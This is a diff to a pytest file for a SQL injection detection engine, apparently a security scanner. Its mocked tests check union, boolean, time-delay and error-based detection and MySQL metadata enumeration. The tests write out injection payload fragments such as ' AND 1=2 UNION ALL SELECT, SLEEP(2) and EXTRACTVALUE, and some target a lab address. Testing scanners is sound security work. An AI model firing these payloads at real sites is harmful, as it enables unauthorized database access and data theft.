@@ -305,14 +305,17 @@ def test_mysql_metadata_enumeration_finds_seven_quoted_columns_and_later_visible
     from urllib.parse import parse_qs, unquote_plus, urlsplit
     from swarm.engines.sql.engine import enumerate_mysql_metadata
 
-    url = "http://192.168.107.111/store/bookPerPub.php?pubid=6"
+    url = "http://192.168.107.111/store/book.php?bookisbn=978-1-44937-075-6"
     seen = []
 
     def request(candidate):
         seen.append(candidate)
-        payload = unquote_plus(parse_qs(urlsplit(candidate).query)["pubid"][0])
+        payload = unquote_plus(parse_qs(urlsplit(candidate).query)["bookisbn"][0])
         markers = ["SWARM_UNION_7F3A91", *(f"SWARM_UCOL_{index:02d}_7F3A91" for index in range(2, 8))]
-        if "' UNION ALL SELECT " in payload and all(marker in payload for marker in markers):
+        if (
+            "' AND 1=2 UNION ALL SELECT " in payload
+            and all(marker in payload for marker in markers)
+        ):
             return response(candidate, markers[2].encode())
         if "SWARM_SCHEMAS:" in payload:
             return response(
@@ -322,19 +325,20 @@ def test_mysql_metadata_enumeration_finds_seven_quoted_columns_and_later_visible
         return response(candidate)
 
     result = enumerate_mysql_metadata(
-        url, "pubid", request, include_tables=False,
+        url, "bookisbn", request, include_tables=False,
     )
 
     assert result.schemas == ("information_schema", "store")
     assert result.database_name == ""
-    assert any("SWARM_UCOL_07_7F3A91" in unquote_plus(parse_qs(urlsplit(item).query)["pubid"][0])
+    assert any("SWARM_UCOL_07_7F3A91" in unquote_plus(parse_qs(urlsplit(item).query)["bookisbn"][0])
                for item in seen)
+    assert all("COLLATE utf8mb4_bin" not in unquote_plus(item) for item in seen)
     metadata_payloads = [
         payload for item in seen
-        if "SWARM_SCHEMAS:" in (payload := unquote_plus(parse_qs(urlsplit(item).query)["pubid"][0]))
+        if "SWARM_SCHEMAS:" in (payload := unquote_plus(parse_qs(urlsplit(item).query)["bookisbn"][0]))
     ]
     assert len(metadata_payloads) == 2
-    assert all("' UNION ALL SELECT " in item for item in metadata_payloads)
+    assert all("' AND 1=2 UNION ALL SELECT " in item for item in metadata_payloads)
     assert all(item.count("NULL") == 6 for item in metadata_payloads)
 
 
@@ -525,3 +529,233 @@ def test_mysql_get_detects_only_read_only_stacked_constant_marker():
     )
     assert '"read_only":true' in finding.evidence_json
     assert "FROM" not in finding.evidence_json
+
+
+def test_first_row_only_page_unions_require_false_predicate_suppression():
+    from urllib.parse import parse_qs, unquote_plus, urlsplit
+
+    url = "https://example.test/item?id=7"
+    baseline_body = b"<html><td>original database row</td></html>"
+    seen = []
+
+    def request(candidate):
+        payload = unquote_plus(parse_qs(urlsplit(candidate).query)["id"][0])
+        seen.append(payload)
+        # Simulates an application that renders only the first result row:
+        # the UNION canary is visible only when the original row is suppressed.
+        if "' AND 1=2 UNION ALL SELECT " in payload and "SWARM_UNION_7F3A91" in payload:
+            return response(candidate, b"<html><td>SWARM_UNION_7F3A91</td></html>")
+        return response(candidate, baseline_body)
+
+    result = assess_get_parameter(
+        url, "id", response(url, baseline_body), request, dbms="mysql"
+    )
+    union_findings = [
+        item for item in result.findings
+        if '"detection":"active_union_marker"' in item.evidence_json
+    ]
+    assert union_findings
+    assert result.report["union"]["column_count"] == 1
+    assert result.report["union"]["visible_columns"] == [1]
+    assert any("AND 1=2 UNION ALL SELECT" in item for item in seen)
+    assert not any(
+        "UNION ALL SELECT" in item and "AND 1=2" not in item
+        for item in seen
+    )
+
+
+def test_union_marker_only_inside_sql_error_text_is_rejected():
+    url = "https://example.test/item?id=7"
+
+    def request(candidate):
+        if "SWARM_UNION_7F3A91" in candidate:
+            return response(
+                candidate,
+                b"Can't retrieve data You have an error in your SQL syntax near "
+                b"'SWARM_UNION_7F3A91' at line 1",
+            )
+        return response(candidate)
+
+    result = assess_get_parameter(url, "id", response(url), request, dbms="mysql")
+    assert not any(
+        '"detection":"active_union_marker"' in item.evidence_json
+        for item in result.findings
+    )
+    assert result.report["union"] is None
+    assert result.report["techniques"]["union"]["status"] == "negative"
+
+
+def test_version_metadata_rejects_marker_inside_sql_error_fragment():
+    url = "https://example.test/item?id=7"
+
+    def request(candidate):
+        if "SWARM_VERSION:" in candidate:
+            return response(
+                candidate,
+                b"Can't retrieve data You have an error in your SQL syntax near "
+                b"'SWARM_VERSION:',VERSION())-- '' at line 1",
+            )
+        if "SWARM_UNION_7F3A91" in candidate:
+            return response(candidate, b"SWARM_UNION_7F3A91")
+        return response(candidate)
+
+    result = assess_get_parameter(url, "id", response(url), request, dbms="mysql")
+    assert not any(
+        '"detection":"dbms_version_metadata"' in item.evidence_json
+        for item in result.findings
+    )
+    assert result.report["enumeration"]["attempted"] is True
+    assert result.report["enumeration"]["confirmed"] is False
+
+
+def test_metadata_requires_two_matching_responses():
+    from urllib.parse import parse_qs, unquote_plus, urlsplit
+    from swarm.engines.sql.engine import enumerate_mysql_metadata
+
+    url = "https://example.test/item?id=7"
+    schema_values = [
+        b"SWARM_SCHEMAS:696e666f726d6174696f6e5f736368656d61",
+        b"SWARM_SCHEMAS:6d7574696c6c69646165",
+    ]
+    calls = 0
+
+    def request(candidate):
+        nonlocal calls
+        payload = unquote_plus(parse_qs(urlsplit(candidate).query)["id"][0])
+        if "SWARM_SCHEMAS:" in payload:
+            calls += 1
+            return response(candidate, schema_values[(calls - 1) % 2])
+        return response(candidate)
+
+    with pytest.raises(ValueError, match="not repeatable"):
+        enumerate_mysql_metadata(
+            url, "id", request, union_columns=1, database_name="mutillidae",
+            include_tables=False,
+        )
+
+
+def test_dual_query_endpoint_reports_union_negative_but_confirms_other_techniques():
+    from urllib.parse import parse_qs, unquote_plus, urlsplit
+
+    url = "https://example.test/bookPerPub.php?pubid=6"
+    baseline_body = b"<html>publisher and books</html>"
+    seen = []
+
+    def request(candidate):
+        payload = unquote_plus(parse_qs(urlsplit(candidate).query)["pubid"][0])
+        seen.append(payload)
+        if "SLEEP(2)" in payload:
+            return response(candidate, baseline_body, duration=2200)
+        if "UNION" in payload.upper():
+            # The same parameter feeds two queries with different column
+            # counts, so every UNION width fails in one of them.
+            return response(
+                candidate,
+                b"Can't retrieve data The used SELECT statements have a different number of columns",
+            )
+        if "EXTRACTVALUE" in payload:
+            return response(candidate, b"Can't retrieve data XPATH syntax error: '~SWARM_ERR_7F3A91'")
+        if "' AND '1'='2" in payload or " AND 1=2" in payload:
+            return response(candidate, b"<html>empty</html>")
+        return response(candidate, baseline_body)
+
+    result = assess_get_parameter(
+        url, "pubid", response(url, baseline_body), request, dbms="mysql"
+    )
+    assert any('"detection":"active_boolean_differential"' in item.evidence_json for item in result.findings)
+    assert any('"detection":"active_time_delay"' in item.evidence_json for item in result.findings)
+    assert not any('"detection":"active_union_marker"' in item.evidence_json for item in result.findings)
+    assert result.report["union"] is None
+    assert result.report["enumeration"]["attempted"] is False
+    assert result.report["enumeration"]["confirmed"] is False
+    assert result.report["techniques"]["union"]["status"] == "negative"
+    assert result.report["final_status"] == "confirmed"
+    assert not any("SWARM_VERSION:" in payload or "SWARM_SCHEMAS:" in payload for payload in seen)
+
+
+def test_assessment_report_and_probe_callback_include_required_evidence_fields():
+    url = "https://example.test/item?id=7"
+    probes = []
+    payloads = []
+
+    def request(candidate):
+        return response(candidate)
+
+    result = assess_get_parameter(
+        url, "id", response(url), request, dbms=None,
+        payload_callback=lambda technique, payload, repetition, status:
+            payloads.append((technique, payload, repetition, status)),
+        probe_callback=probes.append,
+    )
+    report = result.report
+    for field_name in (
+        "method", "endpoint", "parameter", "context", "dbms", "dbms_confidence",
+        "techniques_run", "techniques", "requests", "duration_ms", "union",
+        "enumeration", "final_status", "confidence", "severity", "failure_reasons",
+    ):
+        assert field_name in report
+    assert report["method"] == "GET"
+    assert report["endpoint"] == "https://example.test/item"
+    assert report["parameter"] == "id"
+    assert report["context"] == "numeric"
+    for technique in ("boolean", "error", "time", "union", "stacked", "inline", "enumeration"):
+        item = report["techniques"][technique]
+        assert item["status"] in {"confirmed", "inconclusive", "negative", "skipped"}
+        for key in ("requests", "statuses", "response_bytes", "duration_ms", "failure_reason"):
+            assert key in item
+    assert report["requests"] == sum(
+        item["requests"] for item in report["techniques"].values()
+    )
+    assert probes and payloads
+    for probe in probes:
+        assert probe["phase"] == "probe"
+        assert isinstance(probe["technique"], str)
+        assert 100 <= probe["status"] <= 599
+        assert probe["response_bytes"] >= 0
+        assert probe["duration_ms"] >= 0
+        assert isinstance(probe["outcome"], str)
+        assert isinstance(probe["failure_reason"], str)
+
+
+def test_metadata_union_value_uses_false_predicate_in_all_mysql_contexts():
+    from swarm.engines.sql.engine import _mysql_metadata_union_value, classify_parameter_context
+
+    single = classify_parameter_context("q", "alice")
+    numeric = classify_parameter_context("id", "7")
+    double = classify_parameter_context("q", '"alice"')
+    assert _mysql_metadata_union_value("alice", single, "'VERSION()'", 1) == (
+        "alice' AND 1=2 UNION ALL SELECT 'VERSION()'-- "
+    )
+    assert _mysql_metadata_union_value("7", numeric, "'VERSION()'", 1, quote_style="numeric") == (
+        "7 AND 1=2 UNION ALL SELECT 'VERSION()'-- "
+    )
+    assert _mysql_metadata_union_value("7", numeric, "'VERSION()'", 1, quote_style="double") == (
+        '7" AND 1=2 UNION ALL SELECT \'VERSION()\'-- '
+    )
+
+
+def test_boolean_differential_normalizes_html_escaped_reflection():
+    from html import escape
+    from urllib.parse import parse_qs, unquote_plus, urlsplit
+
+    url = "https://example.test/book.php?bookisbn=978-1-44937-075-6"
+    selected = "978-1-44937-075-6"
+
+    def request(candidate):
+        value = unquote_plus(parse_qs(urlsplit(candidate).query)["bookisbn"][0])
+        found = "AND '1'='2" not in value
+        row = "<td>Book row</td>" if found else "<p>Empty book</p>"
+        body = (
+            f"<html>{row}<input value='{escape(value, quote=True)}'></html>"
+        ).encode()
+        return response(candidate, body)
+
+    baseline = response(
+        url,
+        f"<html><td>Book row</td><input value='{selected}'></html>".encode(),
+    )
+    result = assess_get_parameter(url, "bookisbn", baseline, request, dbms=None)
+    assert any(
+        '"detection":"active_boolean_differential"' in item.evidence_json
+        for item in result.findings
+    )
